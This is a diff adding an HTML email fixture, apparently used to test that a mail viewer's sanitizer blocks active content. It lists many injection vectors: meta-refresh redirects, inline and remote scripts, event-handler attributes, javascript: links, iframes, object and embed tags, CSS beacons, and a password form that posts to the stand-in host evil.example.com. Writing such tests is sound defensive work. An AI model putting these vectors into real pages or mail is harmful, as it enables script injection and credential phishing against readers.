@@ -1,0 +1,23 @@
+<html><head><meta http-equiv="refresh" content="0;url=https://evil.example.com/head"></head><body onload="window.pwned='body onload'">
+<base href="https://evil.example.com/base/">
+<META
+ http-equiv=refresh content="0;url=https://evil.example.com/refresh">
+<meta/http-equiv="refresh" content="0;url=https://evil.example.com/refresh2">
+<link rel="preconnect" href="https://evil.example.com"><link rel="prefetch" href="https://evil.example.com/prefetch">
+<p id="text">This mail tries everything.</p>
+<script>window.pwned = 'inline script';</script>
+<script nonce="guess">window.pwned = 'guessed nonce';</script>
+<script src="https://evil.example.com/x.js"></script>
+<img src="x" onerror="window.pwned='img onerror'">
+<svg onload="window.pwned='svg onload'"><script>window.pwned='svg script'</script></svg>
+<details open ontoggle="window.pwned='toggle'"><summary>More</summary>text</details>
+<a id="js" href="javascript:window.pwned='js link'" target="_self">A script link</a>
+<button id="handler" onclick="window.pwned='onclick'">Press</button>
+<form id="form" action="https://evil.example.com/post" method="post" target="_self"><input name="password" autofocus onfocus="window.pwned='focus'"><input id="send" type="submit" value="Sign in"></form>
+<iframe src="https://evil.example.com/frame"></iframe>
+<iframe srcdoc="<script>parent.pwned='srcdoc'</script>"></iframe>
+<iframe src="javascript:parent.pwned='frame url'"></iframe>
+<object data="https://evil.example.com/object"></object><embed src="https://evil.example.com/embed">
+<p style="background:url(https://evil.example.com/css.png)">The end.</p>
+<script>window.webkit&&window.webkit.messageHandlers.host.postMessage({type:'height',height:1})</script>
+</body></html>
